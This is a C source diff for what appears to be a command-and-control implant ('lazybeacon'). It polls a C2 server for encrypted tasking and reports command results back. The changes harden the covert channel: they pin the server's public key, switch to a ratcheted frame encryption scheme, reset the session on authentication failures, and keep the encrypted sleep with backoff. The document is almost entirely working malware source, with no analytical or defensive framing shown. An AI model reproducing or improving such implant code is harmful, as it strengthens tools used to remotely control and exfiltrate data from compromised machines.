@@ -50,18 +50,56 @@ static int g_seal_enabled;
 static int g_cfg_sealed;
 static uint8_t g_cfg_nonce[8];
 
+#ifndef LB2_SERVER_PUBKEY_HEX
+#define LB2_SERVER_PUBKEY_HEX ""
+#endif
+
 static lb2_client_t g_lb2_client;
 static lb2_session_keys_t g_lb2_keys;
-static lb2_replay_t g_lb2_replay;
-static uint64_t g_lb2_counter = 1;
+static lb2_ratchet_t g_lb2_ratchet;
 static int g_lb2_ready = 0;
+static int g_lb2_frame_failures = 0;
 static char g_lb2_session_id[256] = "";
+
+static int bsb_hex_nibble(char c) {
+    if (c >= '0' && c <= '9') return c - '0';
+    if (c >= 'a' && c <= 'f') return c - 'a' + 10;
+    if (c >= 'A' && c <= 'F') return c - 'A' + 10;
+    return -1;
+}
+
+static int bsb_parse_server_pubkey(const char *hex, uint8_t out[32]) {
+    if (!hex) return -1;
+    const char *env = getenv("LZ2_SERVER_PUBKEY");
+    if (env && env[0]) hex = env;
+    if (!hex || strlen(hex) != 64) return -1;
+    for (int i = 0; i < 32; ++i) {
+        int hi = bsb_hex_nibble(hex[i * 2]);
+        int lo = bsb_hex_nibble(hex[i * 2 + 1]);
+        if (hi < 0 || lo < 0) return -1;
+        out[i] = (uint8_t)((hi << 4) | lo);
+    }
+    return 0;
+}
+
+static void bsb_lb2_reset(void) {
+    g_lb2_ready = 0;
+    g_lb2_frame_failures = 0;
+    g_lb2_session_id[0] = '\0';
+    bsb_set_lazybeacon_session("");
+    bw_scrub(&g_lb2_keys, sizeof(g_lb2_keys));
+    bw_scrub(&g_lb2_ratchet, sizeof(g_lb2_ratchet));
+    bw_scrub(&g_lb2_client, sizeof(g_lb2_client));
+}
 
 static int bsb_lb2_handshake(const bsb_config_t *cfg)
 {
     char url[BSB_MAX_URL + 64];
     char sid_buf[256] = "";
     if (!cfg || !cfg->c2.url[0])
+        return -1;
+    uint8_t pinned[32];
+    if (bsb_parse_server_pubkey(LB2_SERVER_PUBKEY_HEX, pinned) != 0)
         return -1;
     if (lb2_client_init(&g_lb2_client) != 0)
         return -1;
@@ -71,7 +109,7 @@ static int bsb_lb2_handshake(const bsb_config_t *cfg)
         return -1;
     snprintf(url, sizeof(url), "%s/api/beacon/handshake", cfg->c2.url);
     http_response_t resp = https_request_data(cfg, url, "POST", (const unsigned char *)hello, hello_len);
-    if (!resp.data || resp.len == 0)
+    if (!resp.data || resp.len == 0 || resp.status != 200)
     {
         free(resp.data);
         return -1;
@@ -110,14 +148,13 @@ static int bsb_lb2_handshake(const bsb_config_t *cfg)
         free(reply);
         return -1;
     }
-    int rc = lb2_client_finish(&g_lb2_client, (const char *)reply, (size_t)reply_len, &g_lb2_keys);
+    int rc = lb2_client_finish(&g_lb2_client, (const char *)reply, (size_t)reply_len, pinned, &g_lb2_keys);
     free(reply);
-    if (rc != 0)
-        return -1;
+    if (rc != 0) { bsb_lb2_reset(); return -1; }
+    if (lb2_ratchet_for_session(&g_lb2_ratchet, &g_lb2_keys, 0) != 0) { bsb_lb2_reset(); return -1; }
     snprintf(g_lb2_session_id, sizeof(g_lb2_session_id), "%s", sid_buf);
     bsb_set_lazybeacon_session(g_lb2_session_id);
-    lb2_replay_init(&g_lb2_replay);
-    g_lb2_counter = lb2_random_counter();
+    g_lb2_frame_failures = 0;
     g_lb2_ready = 1;
     return 0;
 }
@@ -242,11 +279,11 @@ static void report_result(const bsb_config_t *cfg, const char *command, const ch
         return;
     }
     size_t json_len = strlen(json_str);
-    size_t sealed_cap = json_len + 128;
+    size_t sealed_cap = json_len + 256;
     unsigned char *sealed = (unsigned char *)malloc(sealed_cap);
     size_t sealed_len = 0;
-    if (!sealed || lb2_seal(&g_lb2_keys, 0, g_lb2_counter++, (const uint8_t *)json_str, json_len,
-                            NULL, 0, sealed, sealed_cap, &sealed_len) != 0)
+    if (!sealed || lb2_ratchet_seal_frame(&g_lb2_ratchet, 0, (const uint8_t *)json_str, json_len,
+                                          NULL, 0, sealed, sealed_cap, &sealed_len, NULL, NULL) != 0)
     {
         free(sealed);
         free(json_str);
@@ -257,6 +294,8 @@ static void report_result(const bsb_config_t *cfg, const char *command, const ch
     char report_url[BSB_MAX_URL + BSB_MAX_CLIENT_ID + 64];
     snprintf(report_url, sizeof(report_url), "%s/api/lazybeacon/report/%s", cfg->c2.url, cfg->c2.client_id);
     http_response_t llresp = https_request_data(cfg, report_url, "POST", sealed, sealed_len);
+    if (llresp.status == 401 || llresp.status == 403)
+        bsb_lb2_reset();
     free(llresp.data);
     free(sealed);
     free(json_str);
@@ -648,7 +687,15 @@ int main(int argc, char **argv)
         char poll_url[BSB_MAX_URL + BSB_MAX_CLIENT_ID + 64];
         snprintf(poll_url, sizeof(poll_url), "%s/api/lazybeacon/poll/%s", cfg.c2.url, cfg.c2.client_id);
         http_response_t frame_resp = https_request(&cfg, poll_url, "GET", NULL);
-        if (!frame_resp.data || frame_resp.len < LB2_HEADER_BYTES + LB2_TAG_BYTES)
+        if (frame_resp.status == 401 || frame_resp.status == 403)
+        {
+            free(frame_resp.data);
+            bsb_lb2_reset();
+            sleep_sealed(&cfg, bsb_backoff_next(&backoff));
+            continue;
+        }
+        if (frame_resp.status != 200 || !frame_resp.data ||
+            frame_resp.len < LB2_RATCHET_FRAME_HEADER_BYTES + 12 + 16)
         {
             free(frame_resp.data);
             sleep_sealed(&cfg, bsb_backoff_next(&backoff));
@@ -657,18 +704,21 @@ int main(int argc, char **argv)
         size_t plain_cap = frame_resp.len + 1;
         char *plaintext = (char *)malloc(plain_cap);
         size_t plain_len = 0;
-        int opened = plaintext ? lb2_open(&g_lb2_keys, 1, (const uint8_t *)frame_resp.data,
-                                          frame_resp.len, NULL, 0, &g_lb2_replay,
+        int opened = plaintext ? lb2_ratchet_open_frame(&g_lb2_ratchet, 1,
+                                          (const uint8_t *)frame_resp.data,
+                                          frame_resp.len, NULL, 0,
                                           (uint8_t *)plaintext, plain_cap, &plain_len) : -1;
         free(frame_resp.data);
         if (opened != 0)
         {
             free(plaintext);
-            g_lb2_ready = 0;
-            bsb_set_lazybeacon_session("");
+            g_lb2_frame_failures++;
+            if (g_lb2_frame_failures >= 5)
+                bsb_lb2_reset();
             sleep_sealed(&cfg, bsb_backoff_next(&backoff));
             continue;
         }
+        g_lb2_frame_failures = 0;
         plaintext[plain_len] = '\0';
         if (plain_len == 0)
         {
